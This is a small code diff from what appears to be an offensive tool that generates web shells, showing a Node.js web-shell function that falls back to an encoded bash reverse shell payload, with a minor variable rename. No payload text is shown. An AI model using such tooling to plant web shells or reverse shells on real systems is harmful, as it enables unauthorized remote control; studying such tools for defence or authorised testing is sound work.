@@ -376,6 +376,7 @@ create_image_gif_webshell() {
 }
 
 
+
 create_nodejs_webshell() {
     if [[ -z $webshell_filename ]]; then
         webshell_filename="node.js"
@@ -383,7 +384,7 @@ create_nodejs_webshell() {
     cp $SCRIPTDIR/../js/node.js "$webshell_filename"
     if [[ -z "$cmd" ]]; then
         cmd=$(get_bash_reverse_shell)
-        encode_ifss=true
+        local encode_space=true
         cmd=$(encode_bash_payload "$cmd")
     fi
     local cmd_replacement=$(escape_sed "$cmd")
